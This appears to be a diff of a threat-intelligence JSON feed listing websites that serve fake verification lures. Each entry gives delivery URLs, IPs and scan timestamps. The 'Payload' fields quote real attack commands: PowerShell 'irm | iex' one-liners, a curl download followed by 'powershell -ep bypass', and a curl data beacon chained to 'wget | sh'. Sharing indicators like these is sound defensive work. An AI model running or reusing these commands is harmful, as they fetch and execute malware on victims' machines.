@@ -1,5 +1,127 @@
 [
   {
+    "UrlDomain": "hospitalsierramadre.com",
+    "DeliveryUrl": [
+      "verification-code.com"
+    ],
+    "PayloadUrl": [
+      "https://verification-code.com/8pchkbdes5/9c06e5f49f012670"
+    ],
+    "IP": [
+      "160.153.0.134"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://verification-code[.]com/8pchkbdes5/9c06e5f49f012670')|iex",
+    "ResolvedDownloadUrl": [
+      "https://verification-code.com/8pchkbdes5/9c06e5f49f012670"
+    ],
+    "ReportId": "cmxjqyowr075o0omlvrogsxj0",
+    "ScannedAt": "2026-12-12T01:39:32.902000+00:00"
+  },
+  {
+    "UrlDomain": "whatsjsme.com",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "document.head.appendchild",
+      "document.body.style",
+      "document.documentelement.style",
+      "window.parent.postmessage",
+      "navigator.useragentdata.platform",
+      "cfm.classlist.contains",
+      "body.style.overflow"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/epu8z"
+    ],
+    "IP": [
+      "85.239.149.146"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxjqw4pl07390omlkgabplk8",
+    "ScannedAt": "2026-12-12T01:37:33.478000+00:00"
+  },
+  {
+    "UrlDomain": "vps-ac121158.vps.ovh.net",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "54.38.98.178"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxjqvcx7072d0omlzor54wlc",
+    "ScannedAt": "2026-12-12T01:36:57.382000+00:00"
+  },
+  {
+    "UrlDomain": "ornifans.com",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "54.38.98.178"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxjqv6fh071i0omlfofgr2fp",
+    "ScannedAt": "2026-12-12T01:36:49.036000+00:00"
+  },
+  {
+    "UrlDomain": "cfghvbjknmk.com",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "whatsjsme.com",
+      "document.head.appendchild",
+      "document.body.style",
+      "document.documentelement.style",
+      "window.parent.postmessage",
+      "navigator.useragentdata.platform",
+      "cfm.classlist.contains",
+      "body.style.overflow"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/epu8z"
+    ],
+    "IP": [
+      "151.240.151.201"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxjquktp06zk0omlpko9kwns",
+    "ScannedAt": "2026-12-12T01:36:21.062000+00:00"
+  },
+  {
     "UrlDomain": "bankruptcyattorney4u.com",
     "DeliveryUrl": [
       "woodland-furniture.com"
@@ -8413,30 +8535,5 @@
     ],
     "ReportId": "cmxfi7x3801a20omlob76oifw",
     "ScannedAt": "2026-12-09T02:23:42.197000+00:00"
-  },
-  {
-    "UrlDomain": "leelabarani.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "script.google.com",
-      "script-six-tawny.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "77.37.53.155"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=50398b29-c65a-4517-b204-a4afa09072b3&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fleelabarani[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T02%3A00%3A47.104Z&lastShellAt=2026-12-09T02%3A00%3A47.104Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmxfheqsm018t0omlc2qvn2m0",
-    "ScannedAt": "2026-12-09T02:01:00.975000+00:00"
   }
 ]
